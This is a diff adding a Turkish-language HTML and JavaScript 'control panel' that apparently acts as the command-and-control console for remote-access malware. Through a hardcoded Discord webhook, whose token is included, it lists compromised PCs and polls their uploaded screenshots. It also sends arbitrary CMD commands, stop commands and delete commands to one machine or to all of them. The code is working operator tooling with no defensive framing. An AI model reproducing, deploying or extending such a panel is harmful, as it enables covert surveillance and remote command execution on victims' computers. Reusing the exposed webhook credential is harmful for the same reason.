@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kontrol Paneli</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #0d1117; color: #c9d1d9; font-family: 'Segoe UI', Arial; display: flex; }
+        
+        .sidebar {
+            width: 260px; height: 100vh; background: #161b22;
+            border-right: 1px solid #30363d; padding: 20px; position: fixed;
+        }
+        .sidebar h2 { color: #58a6ff; margin-bottom: 20px; }
+        .pc-item {
+            padding: 12px; margin: 5px 0; border-radius: 8px; cursor: pointer;
+            background: #21262d; font-size: 14px; transition: 0.3s;
+        }
+        .pc-item:hover { background: #30363d; }
+        .pc-item.active { background: #1f6feb; }
+        .dot { width: 10px; height: 10px; border-radius: 50%; display: inline-block; margin-right: 8px; }
+        .online { background: #3fb950; }
+        .offline { background: #f85149; }
+        
+        .main { margin-left: 260px; padding: 30px; flex: 1; }
+        .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
+        .header h1 { color: #58a6ff; }
+        
+        .stats { display: flex; gap: 15px; margin-bottom: 20px; }
+        .stat {
+            background: #161b22; border: 1px solid #30363d; border-radius: 10px;
+            padding: 20px; text-align: center; min-width: 100px;
+        }
+        .stat h3 { color: #8b949e; font-size: 11px; }
+        .stat .num { color: #58a6ff; font-size: 32px; font-weight: bold; }
+        
+        .controls { display: flex; gap: 10px; margin-bottom: 20px; flex-wrap: wrap; }
+        .btn {
+            padding: 10px 20px; border: none; border-radius: 8px; cursor: pointer;
+            font-weight: bold; font-size: 13px; transition: 0.2s;
+        }
+        .btn:hover { opacity: 0.8; }
+        .btn-red { background: #da3633; color: white; }
+        .btn-yellow { background: #d29922; color: black; }
+        .btn-green { background: #238636; color: white; }
+        .btn-blue { background: #1f6feb; color: white; }
+        .btn-all { background: #f85149; color: white; }
+        
+        .screen {
+            background: #161b22; border: 1px solid #30363d; border-radius: 10px;
+            padding: 20px; text-align: center; margin-bottom: 20px;
+        }
+        .screen img { max-width: 100%; max-height: 500px; border-radius: 5px; }
+        .screen .bos { color: #484f58; padding: 80px; }
+        
+        .log {
+            background: #0d1117; border: 1px solid #30363d; border-radius: 10px;
+            padding: 15px; height: 200px; overflow-y: auto; font-family: 'Consolas', monospace;
+            font-size: 12px; color: #8b949e;
+        }
+        .log .yesil { color: #3fb950; }
+        .log .kirmizi { color: #f85149; }
+        .log .mavi { color: #58a6ff; }
+        
+        input[type=text] {
+            padding: 10px; background: #0d1117; border: 1px solid #30363d;
+            color: white; border-radius: 5px; width: 200px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="sidebar">
+    <h2>🖥️ PC'ler</h2>
+    <div id="pcListe"><p style="color:#484f58;">Yukleniyor...</p></div>
+</div>
+
+<div class="main">
+    <div class="header">
+        <h1>🎮 Kontrol Paneli</h1>
+        <div class="stats">
+            <div class="stat"><h3>Toplam</h3><div class="num" id="toplam">0</div></div>
+            <div class="stat"><h3>Online</h3><div class="num" id="online">0</div></div>
+            <div class="stat"><h3>Goruntu</h3><div class="num" id="goruntu">0</div></div>
+        </div>
+    </div>
+    
+    <div class="controls">
+        <button class="btn btn-red" onclick="komut('DURDUR')">⏹️ Seciliyi Durdur</button>
+        <button class="btn btn-yellow" onclick="komut('SIL')">🗑️ Seciliyi Sil</button>
+        <button class="btn btn-all" onclick="tumKomut('DURDUR')">⛔ Tumunu Durdur</button>
+        <button class="btn btn-blue" onclick="cmdKomut()">💻 CMD Komutu</button>
+        <button class="btn btn-green" onclick="yenile()">🔄 Yenile</button>
+        <input type="text" id="cmdInput" placeholder="CMD komutu yaz..." style="margin-left:10px;">
+    </div>
+    
+    <div class="screen">
+        <h3 id="pcAdi" style="color:#58a6ff; margin-bottom:10px;">PC Secilmedi</h3>
+        <img id="ekran" src="" style="display:none;">
+        <div class="bos" id="bos">👈 Soldan PC secin</div>
+    </div>
+    
+    <div class="log" id="log"></div>
+</div>
+
+<script>
+    const WEBHOOK = "https://discord.com/api/webhooks/1520352818387484742/9vj07yznIW8ziaEmssVKXyPBIVBMmvr8Do_4t0wPYeWrEiCARTdro19PeWhSt09iEVs8";
+    let pcList = {};
+    let secili = null;
+    
+    function log(m, tip='') {
+        let l = document.getElementById('log');
+        let t = new Date().toLocaleTimeString();
+        l.innerHTML += `<br><span class="${tip}">[${t}] ${m}</span>`;
+        l.scrollTop = l.scrollHeight;
+    }
+    
+    function komut(tip) {
+        if(!secili) return alert('PC secin!');
+        let k = tip + '_' + secili;
+        fetch(WEBHOOK, {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({content:k})});
+        log('✅ ' + k, 'yesil');
+        if(tip=='SIL') { delete pcList[secili]; secili=null; guncelle(); }
+    }
+    
+    function tumKomut(tip) {
+        if(!confirm('Tum PC\'lere ' + tip + ' gonderilsin mi?')) return;
+        for(let p in pcList) fetch(WEBHOOK, {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({content:tip+'_'+p})});
+        log('✅ Tum PC\'lere ' + tip, 'yesil');
+    }
+    
+    function cmdKomut() {
+        if(!secili) return alert('PC secin!');
+        let cmd = document.getElementById('cmdInput').value;
+        if(!cmd) return alert('Komut yazin!');
+        let k = 'CMD_' + secili + '_' + cmd;
+        fetch(WEBHOOK, {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({content:k})});
+        log('💻 ' + k, 'mavi');
+    }
+    
+    function pcSec(ad) {
+        secili = ad;
+        document.getElementById('pcAdi').textContent = '📷 ' + ad;
+        document.getElementById('bos').style.display = 'none';
+        if(pcList[ad] && pcList[ad].img) {
+            document.getElementById('ekran').src = pcList[ad].img;
+            document.getElementById('ekran').style.display = 'block';
+        }
+        guncelle();
+    }
+    
+    function guncelle() {
+        let liste = document.getElementById('pcListe');
+        liste.innerHTML = '';
+        let on = 0;
+        for(let p in pcList) {
+            let d = document.createElement('div');
+            d.className = 'pc-item';
+            if(p === secili) d.className += ' active';
+            if(pcList[p].on) on++;
+            d.innerHTML = `<span class="dot ${pcList[p].on?'online':'offline'}"></span>${p}`;
+            d.onclick = () => pcSec(p);
+            liste.appendChild(d);
+        }
+        document.getElementById('toplam').textContent = Object.keys(pcList).length;
+        document.getElementById('online').textContent = on;
+    }
+    
+    function yenile() {
+        log('🔄 Yenileniyor...', 'mavi');
+        fetch(WEBHOOK + '?limit=30').then(r=>r.json()).then(d=>{
+            let say = 0;
+            for(let m of d) {
+                if(m.attachments) for(let a of m.attachments) {
+                    let ad = a.filename.replace('.png','');
+                    if(!pcList[ad]) pcList[ad] = {on:true, img:a.url};
+                    else { pcList[ad].img = a.url; pcList[ad].on = true; }
+                    say++;
+                }
+                if(m.content && m.content.includes('kapatildi')) {
+                    let ad = m.content.replace(' kapatildi','');
+                    if(pcList[ad]) pcList[ad].on = false;
+                }
+            }
+            document.getElementById('goruntu').textContent = say;
+            guncelle();
+        });
+    }
+    
+    setInterval(yenile, 15000);
+    yenile();
+    log('🟢 Panel hazir!', 'yesil');
+</script>
+
+</body>
+</html>
